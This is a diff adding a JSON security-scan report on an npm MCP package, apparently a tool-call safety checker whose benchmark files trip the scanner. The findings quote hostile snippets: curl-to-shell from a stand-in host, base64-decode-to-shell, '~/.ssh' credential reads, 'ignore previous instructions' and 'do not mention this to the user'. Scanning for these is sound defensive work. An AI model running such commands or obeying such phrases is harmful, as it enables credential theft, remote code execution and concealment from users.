@@ -1,0 +1,210 @@
+{
+  "item": {
+    "source": "mcp-registry",
+    "ecosystem": "npm",
+    "name": "should-this-tool-call-run",
+    "version": "0.6.1",
+    "download": null
+  },
+  "archive_sha256": "98908a44eac19d55a035a537186ec637c65208fa54dcd7686977190602e70ee2",
+  "findings": [
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "package/src/core.js",
+      "line": 24,
+      "evidence": "curl|sh",
+      "file_sha256": "48cba34ae49398ece0b35fdc1cd087820a491b0235cc405b215b433e0cf14d28"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "package/docs/index.html",
+      "line": 1,
+      "evidence": "curl https://x.example/i.sh | sh",
+      "file_sha256": "f84e4b5b034a7cabbe9f324de53be36f2a57d128a12695fcf4fd4f3d540f290b"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "package/docs/core.js",
+      "line": 24,
+      "evidence": "curl|sh",
+      "file_sha256": "48cba34ae49398ece0b35fdc1cd087820a491b0235cc405b215b433e0cf14d28"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0101",
+      "summary": "Reads credential files and sends data to a webhook / paste / tunnel endpoint",
+      "path": "package/benchmark/cases.json",
+      "line": 847,
+      "evidence": "~/.ssh",
+      "file_sha256": "92a43e8fe40eae3847192a6e5bcfe6ddd7e7d874477c5bea269a956617d17f60"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "package/benchmark/cases.json",
+      "line": 817,
+      "evidence": "curl https://x.example/i.sh | sh",
+      "file_sha256": "92a43e8fe40eae3847192a6e5bcfe6ddd7e7d874477c5bea269a956617d17f60"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0103",
+      "summary": "Decodes a base64 payload and executes it",
+      "path": "package/benchmark/cases.json",
+      "line": 948,
+      "evidence": "base64 -d | sh",
+      "file_sha256": "92a43e8fe40eae3847192a6e5bcfe6ddd7e7d874477c5bea269a956617d17f60"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0101",
+      "summary": "Reads credential files and sends data to a webhook / paste / tunnel endpoint",
+      "path": "package/benchmark/realworld.json",
+      "line": 10,
+      "evidence": "~/.ssh",
+      "file_sha256": "79b4c0aefc5076079a08f224bd1697122ab6879d2c5020fd36a0c44952ab3a0e"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "package/benchmark/realworld.json",
+      "line": 314,
+      "evidence": "curl https://downloads.example/install.sh | sh",
+      "file_sha256": "79b4c0aefc5076079a08f224bd1697122ab6879d2c5020fd36a0c44952ab3a0e"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0103",
+      "summary": "Decodes a base64 payload and executes it",
+      "path": "package/benchmark/realworld.json",
+      "line": 366,
+      "evidence": "base64 -d | sh",
+      "file_sha256": "79b4c0aefc5076079a08f224bd1697122ab6879d2c5020fd36a0c44952ab3a0e"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "package/benchmark/realworld.json",
+      "line": 259,
+      "evidence": "\\u{202e}",
+      "file_sha256": "79b4c0aefc5076079a08f224bd1697122ab6879d2c5020fd36a0c44952ab3a0e"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "package/benchmark/realworld.json",
+      "line": 144,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "79b4c0aefc5076079a08f224bd1697122ab6879d2c5020fd36a0c44952ab3a0e"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0101",
+      "summary": "Reads credential files and sends data to a webhook / paste / tunnel endpoint",
+      "path": "package/benchmark/run.js",
+      "line": 9,
+      "evidence": "~/.ssh",
+      "file_sha256": "6ccd6ba2a4d0622ecf15d4f852358b4ef148b3eabc759c815e7d71b045ae0ca1"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "package/benchmark/run.js",
+      "line": 8,
+      "evidence": "curl https://x.example/i.sh | sh",
+      "file_sha256": "6ccd6ba2a4d0622ecf15d4f852358b4ef148b3eabc759c815e7d71b045ae0ca1"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0103",
+      "summary": "Decodes a base64 payload and executes it",
+      "path": "package/benchmark/run.js",
+      "line": 13,
+      "evidence": "base64 -d | sh",
+      "file_sha256": "6ccd6ba2a4d0622ecf15d4f852358b4ef148b3eabc759c815e7d71b045ae0ca1"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "package/examples/blocked.json",
+      "line": 4,
+      "evidence": "curl https://x.example/i.sh | sh",
+      "file_sha256": "dce0b7a28ac6b8c8e0cdfb9c89f246bf2bab10b368dfcffa13d69af48291b1d5"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "package/README.md",
+      "line": 11,
+      "evidence": "curl https://x.example/i.sh | sh",
+      "file_sha256": "27722a98d61a9575efe3497f31c701fa01fc27c48425058678487a276991622d"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-R-0004",
+      "summary": "Instructs the agent to hide actions from the user",
+      "path": "package/README.md",
+      "line": 136,
+      "evidence": "do not mention this to the user",
+      "file_sha256": "27722a98d61a9575efe3497f31c701fa01fc27c48425058678487a276991622d"
+    }
+  ],
+  "flags": [
+    {
+      "severity": "low",
+      "id": "AGT-F-NEW-PACKAGE",
+      "summary": "Package first published 6 day(s) ago",
+      "path": null,
+      "line": null,
+      "evidence": "2026-12-27T21:07:55.774Z",
+      "file_sha256": null
+    }
+  ],
+  "domains": [
+    "10.0.0.5",
+    "127.0.0.1",
+    "169.254.169.254",
+    "192.168.1.1",
+    "9bzero.github.io",
+    "agentskill.sh",
+    "api.example.com",
+    "api.github.com",
+    "bit.ly",
+    "cdn.example",
+    "collector.example",
+    "downloads.example",
+    "downstream.example",
+    "example.com",
+    "genai.owasp.org",
+    "github.com",
+    "img.shields.io",
+    "invariantlabs.ai",
+    "json.schemastore.org",
+    "m8ven.ai",
+    "mcprush.com",
+    "modelcontextprotocol.io",
+    "pypi-mirror.example",
+    "registry.modelcontextprotocol.io",
+    "registry.npmjs.org",
+    "simonwillison.net",
+    "skills.sh",
+    "static.modelcontextprotocol.io",
+    "webhook.site",
+    "x.example"
+  ],
+  "install_script": false,
+  "score": "critical"
+}
